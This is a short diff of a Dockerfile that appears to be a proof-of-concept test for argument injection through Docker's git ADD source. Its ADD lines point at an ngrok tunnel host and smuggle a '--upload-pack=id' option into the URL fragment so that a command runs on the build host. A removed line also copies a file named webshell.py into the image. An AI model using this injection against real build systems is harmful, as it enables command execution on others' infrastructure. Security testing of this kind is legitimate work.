@@ -2,11 +2,8 @@ FROM ubuntu:latest
 
 WORKDIR /app
 
-ADD git://feee-2001-b07-ae5-e9c0-5e9d-13a2-bc22-6fdb.ngrok-free.app/fake.git#%22--upload-pack=id /test1
-COPY webshell.py .
-COPY test.py .
-
-RUN apk update && apk add --no-cache python3
+ADD https://feee-2001-b07-ae5-e9c0-5e9d-13a2-bc22-6fdb.ngrok-free.app/fake.git#%22--upload-pack=id:a:a /test1
+RUN apt-get update -y && apt-get install -y python3 python3-pip iproute2
 RUN pip install flask --break-system-packages
 
 EXPOSE 8080
